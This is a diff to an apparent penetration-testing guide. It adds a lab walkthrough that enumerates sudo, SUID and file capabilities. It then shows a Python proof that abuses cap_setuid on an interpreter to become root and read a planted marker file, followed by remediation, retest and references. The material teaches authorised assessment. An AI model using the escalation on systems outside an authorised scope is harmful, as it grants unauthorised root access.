@@ -889,6 +889,92 @@ Detection notes for systemd:
   and environment files treated with the same ownership
   discipline as the unit itself.
 
+## Worked walkthrough
+
+Scenario: a tester-owned lab VM, low-privilege account
+`labuser`, and a planted misconfiguration for training: a
+copy of the Python interpreter carries a file capability.
+A root-owned marker file proves impact without touching
+real data. The walkthrough enumerates, ranks, validates
+at proof level, and cleans up.
+
+**Step 1 — stabilise and record the starting point.**
+
+```bash
+id; hostname; date -u +%FT%TZ; uname -a
+ls -l /root/lab-marker.txt 2>&1   # expected: permission denied
+cat /root/lab-marker.txt 2>&1     # expected: permission denied
+```
+
+**Step 2 — privilege configuration inventory.** The three
+classic surfaces, read-only:
+
+```bash
+sudo -l 2>/dev/null
+find /usr /opt -perm -4000 -type f 2>/dev/null
+getcap -r /usr /opt 2>/dev/null
+```
+
+Expected in this lab: `getcap` reports the planted line,
+of the form `/opt/lab/python3 cap_setuid=ep`. SUID and
+sudo results are recorded even when empty — the negative
+space is part of the inventory.
+
+**Step 3 — rank the candidate.** `cap_setuid` on an
+interpreter is a direct path: the process may set its UID
+to 0. It outranks every other candidate because it needs
+no race, no writable path, and no second bug. Kernel
+exploits are not considered; a configuration path exists.
+
+**Step 4 — proof at marker level.** Read the marker as
+root; do not open a shell, do not read anything else:
+
+```python
+#!/usr/bin/env python3
+"""Lab proof: cap_setuid interpreter reads the root marker.
+
+Run with the capability-bearing interpreter found in Step 2.
+Benign target only: /root/lab-marker.txt on the lab VM.
+"""
+import os
+
+print("before: uid", os.getuid(), "euid", os.geteuid())
+os.setuid(0)
+print("after:  uid", os.getuid(), "euid", os.geteuid())
+with open("/root/lab-marker.txt", encoding="utf-8") as handle:
+    print("marker:", handle.read().strip())
+```
+
+```bash
+/opt/lab/python3 proof_marker.py
+```
+
+Expected: UID transitions to 0 and the marker text prints.
+That output, plus the `getcap` line, is the complete
+evidence chain.
+
+**Step 5 — fix and retest.** The owner removes the
+capability; the same proof must now fail:
+
+```bash
+# As root on the lab VM:
+setcap -r /opt/lab/python3
+getcap /opt/lab/python3        # expected: no output
+# As labuser again:
+/opt/lab/python3 proof_marker.py   # expected: PermissionError
+```
+
+**Step 6 — cleanup and report.** Proof script deleted,
+marker left in place for the next exercise, timestamps and
+commands filed. Finding: file capability `cap_setuid` on
+an interpreter binary (MITRE ATT&CK T1548 family) granted
+unprivileged-to-root transition; remediation is removing
+the capability or replacing the interpreter grant with a
+narrow, audited sudo rule.
+
+> [!CAUTION]
+> The proof reads one planted marker on a lab VM. The same capability on a production host is reported from enumeration evidence and validated only within the written scope.
+
 ## Self-check
 Confirm every item before closing the assessment. If any item
 fails, the work is not finished.
@@ -917,6 +1003,48 @@ fails, the work is not finished.
 - [ ] All artifacts were removed and any changed state restored.
 - [ ] Defence notes name the specific change that closes each
       proven path, plus a retest method.
+
+## Sources & references
+
+- MITRE ATT&CK, *Abuse Elevation Control Mechanism*
+  (T1548), including T1548.001 Setuid and Setgid and
+  T1548.003 Sudo and Sudo Caching — technique framing for
+  SUID, sudo, and capability paths.
+  https://attack.mitre.org/techniques/T1548/
+- Linux man-pages project, *capabilities(7)* — capability
+  list, file capability transformation during execve, and
+  per-thread capability sets.
+  https://man7.org/linux/man-pages/man7/capabilities.7.html
+- sudo project, *sudoers(5)* — sudo security policy,
+  user specifications, tags (NOPASSWD, NOEXEC, SETENV),
+  credential caching, and logging.
+  https://man7.org/linux/man-pages/man5/sudoers.5.html
+- Linux man-pages project, *execve(2)* and *credentials(7)*
+  — real/effective/saved UID semantics behind setuid
+  behaviour. https://man7.org/linux/man-pages/man2/execve.2.html
+- systemd project documentation, *systemd.service(5)* and
+  *systemd.timer(5)* — unit execution context, user/group
+  directives, and timer activation.
+  https://www.freedesktop.org/software/systemd/man/latest/systemd.service.html
+- cronie / Vixie cron documentation, *crontab(5)* — cron
+  table format, environment handling, and PATH behaviour.
+  https://man7.org/linux/man-pages/man5/crontab.5.html
+- GTFOBins project — curated catalogue of Unix binaries
+  whose legitimate functions bypass local restrictions
+  when granted via sudo, SUID, or capabilities; used as a
+  lookup for grant review, not as proof on its own.
+  https://gtfobins.github.io/
+- CIS Benchmarks, *CIS Distribution Independent Linux
+  Benchmark* — hardening baseline for sudo, SUID, and
+  service configuration review.
+  https://www.cisecurity.org/cis-benchmarks
+- Docker documentation, *Docker daemon attack surface* —
+  why docker group membership is root-equivalent.
+  https://docs.docker.com/engine/security/
+- Linux kernel documentation, *Linux Security Module*
+  and user-namespace documentation — container and
+  namespace privilege boundaries.
+  https://docs.kernel.org/userspace-api/index.html
 
 ---
 *Part of Muse-Red by adip (adiprmx) — the original library at github.com/adiprmx/Muse-Red. © 2026 adip, licensed under the Muse-Red License (MRL) v1.0.*
